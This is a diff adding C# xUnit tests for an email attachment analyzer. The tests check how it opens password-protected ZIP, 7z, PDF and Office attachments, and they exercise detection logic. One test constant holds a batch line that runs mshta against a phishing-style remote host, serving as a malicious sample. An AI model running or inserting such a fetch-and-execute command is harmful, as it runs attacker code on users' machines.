@@ -1,0 +1,143 @@
+using System.Diagnostics;
+using System.IO.Compression;
+using System.Text;
+using NineLives.Core.Models;
+using NineLives.Core.Services;
+using Xunit;
+
+namespace NineLives.Tests;
+
+/// <summary>Archives with a password that is not a secret: the email names it, or it is the usual one for samples.</summary>
+public sealed class ProtectedArchiveTests
+{
+    private const string Script = "@echo off\r\nmshta https://files.sign-in.cfd/a\r\n";
+    private static readonly StaticArtifactAnalyzer Analyzer = new(new IocExtractor());
+
+    private static byte[] Zip(string password, ZipEncryptionMethod method, params (string Name, string Text)[] files)
+    {
+        var archive = new MemoryStream();
+        using (var zip = new ZipArchive(archive, ZipArchiveMode.Create, leaveOpen: true))
+        {
+            foreach (var (name, text) in files)
+            {
+                using var writer = new StreamWriter(zip.CreateEntry(name, password, method).Open());
+                writer.Write(text);
+            }
+        }
+
+        return archive.ToArray();
+    }
+
+    private static byte[] Sample(string name) => File.ReadAllBytes(Path.Combine(AppContext.BaseDirectory, "Samples", name));
+
+    private static StaticArtifactAnalysisResult Email(string body, string name, byte[] file) => Analyzer.Analyze("a.eml", Encoding.UTF8.GetBytes(
+        $"From: Ann <ann@garden-club.org>\r\nTo: bo@contoso.com\r\nSubject: Invoice\r\nMIME-Version: 1.0\r\nContent-Type: multipart/mixed; boundary=b\r\n\r\n--b\r\nContent-Type: text/html; charset=utf-8\r\n\r\n<html><body>{body}</body></html>\r\n" +
+        $"--b\r\nContent-Type: application/octet-stream\r\nContent-Disposition: attachment; filename=\"{name}\"\r\nContent-Transfer-Encoding: base64\r\n\r\n{Convert.ToBase64String(file)}\r\n--b--\r\n"));
+
+    [Theory]
+    [InlineData("infected", ZipEncryptionMethod.ZipCrypto)]
+    [InlineData("infected", ZipEncryptionMethod.Aes256)]
+    [InlineData("1234", ZipEncryptionMethod.Aes128)]
+    public void SampleWithTheUsualPassword_IsOpened(string password, ZipEncryptionMethod method)
+    {
+        var result = Analyzer.Analyze("sample.zip", Zip(password, method, ("note.txt", "Garden"), ("start.bat", Script)));
+
+        Assert.Equal(ThreatVerdict.Suspicious, result.Verdict);
+        Assert.Contains(result.Attachments!, a => a.FileName == "start.bat" && a.Verdict == ThreatVerdict.Suspicious);
+        Assert.Contains(result.Findings, f => f.Contains($"was opened with '{password}'."));
+        Assert.DoesNotContain(result.Findings, AnalysisGap.IsIn);
+    }
+
+    [Theory]
+    [InlineData("The password is Garden#7")]
+    [InlineData("Password: <b>Garden#7</b>.")]
+    [InlineData("Open the file with this code: \u201CGarden#7\u201D")]
+    [InlineData("Pass<span>word</span> for the archive - Garden#7, valid today")]
+    [InlineData("Das Passwort lautet Garden#7")]
+    public void PasswordInTheEmail_OpensTheAttachment(string body)
+    {
+        foreach (var (name, file) in new[]
+        {
+            ("invoice.zip", Zip("Garden#7", ZipEncryptionMethod.Aes256, ("invoice.txt", "Garden club invoice."))), ("invoice.7z", Sample("protected-7z.7z")), ("invoice.7z", Sample("protected-names-7z.7z"))
+        })
+        {
+            var archive = Assert.Single(Email(body, name, file).Attachments!);
+
+            Assert.Contains(archive.Attachments!, a => a is { FileName: "invoice.txt", Verdict: ThreatVerdict.Benign });
+            Assert.Contains(archive.Findings, f => f.Contains("was opened with 'Garden#7', which the email names."));
+        }
+    }
+
+    [Theory]
+    [InlineData("protected-rc4.pdf")]
+    [InlineData("protected-aes-128.pdf")]
+    [InlineData("protected-aes-r5.pdf")]
+    [InlineData("protected-aes-256.pdf")]
+    public void PdfWithThePasswordInTheEmail_IsRead(string sample)
+    {
+        var opened = Assert.Single(Email("The password is Garden#7", "invoice.pdf", Sample(sample)).Attachments!);
+        var closed = Assert.Single(Email("The invoice is attached.", "invoice.pdf", Sample(sample)).Attachments!);
+
+        Assert.Contains(opened.CarvedIocs, i => i.Value == "https://collect.sign-in.cfd/a");
+        Assert.Contains(opened.Findings, f => f.Contains("was opened with 'Garden#7', which the email names."));
+        Assert.DoesNotContain(opened.Findings, AnalysisGap.IsIn);
+        Assert.Equal(ThreatVerdict.Unknown, closed.Verdict);
+    }
+
+    [Fact]
+    public void OfficeFileWithThePasswordInTheEmail_IsRead()
+    {
+        var opened = Assert.Single(Email("The password is Garden#7", "plan.docx", Sample("protected.docx")).Attachments!);
+
+        Assert.Contains(opened.CarvedIocs, i => i.Value == "https://collect.sign-in.cfd/a");
+        Assert.Contains(opened.Findings, f => f.Contains("was opened with one that the email names"));
+        Assert.Equal(ThreatVerdict.Unknown, Assert.Single(Email("The plan is attached.", "plan.docx", Sample("protected.docx")).Attachments!).Verdict);
+    }
+
+    [Fact]
+    public void UnknownPassword_LeavesAGap()
+    {
+        foreach (var (name, file) in new[]
+        {
+            ("a.zip", Zip("Garden#7", ZipEncryptionMethod.ZipCrypto, ("invoice.txt", new string('a', 5000)))), ("a.zip", Zip("Garden#7", ZipEncryptionMethod.Aes256, ("invoice.txt", "a"))), ("a.7z", Sample("protected-7z.7z")), ("a.7z", Sample("protected-names-7z.7z"))
+        })
+        {
+            var result = Email("The invoice is attached. The password follows in another message.", name, file);
+
+            Assert.Equal(ThreatVerdict.Unknown, result.Verdict);
+            Assert.Contains(Assert.Single(result.Attachments!).Findings, f => f.Contains("without a password") && AnalysisGap.IsIn(f));
+        }
+    }
+
+    /// <summary>The older method accepts every 256th password at first.</summary>
+    [Fact]
+    public void PasswordThatOnlySeemsToFit_IsNotTaken()
+    {
+        for (var i = 0; i < 300; i++)
+        {
+            using var zip = new ZipArchive(new MemoryStream(Zip($"Garden#{i}", ZipEncryptionMethod.ZipCrypto, ("a.txt", "Garden"))));
+
+            Assert.Null(ArchivePasswords.FindFor(zip, new AnalysisBudget()));
+            Assert.Equal($"Garden#{i}", ArchivePasswords.FindFor(zip, new AnalysisBudget { Passwords = [$"Garden#{i}"] }));
+        }
+    }
+
+    /// <summary>Whoever writes the archive decides how long the key takes.</summary>
+    [Fact]
+    public void SlowKeysAndManyPasswords_TakeLimitedTime()
+    {
+        var clock = Stopwatch.StartNew();
+        var slow = Sample("protected-7z.7z");
+        for (var i = 0; i < slow.Length - 4; i++)
+        {
+            // The settings of the encryption: 2 to the power of 19 rounds become 2 to the power of 22
+            if (slow.AsSpan(i, 4).SequenceEqual((ReadOnlySpan<byte>)[0x06, 0xF1, 0x07, 0x01]))
+            {
+                slow[i + 5] = (byte)((slow[i + 5] & 0xC0) | 22);
+            }
+        }
+
+        Assert.Equal(ThreatVerdict.Unknown, Email(string.Concat(Enumerable.Range(0, 5000).Select(i => $"<p>password: a{i}</p>")), "a.7z", slow).Verdict);
+        TimeLimit.Check(clock, seconds: 10);
+    }
+}
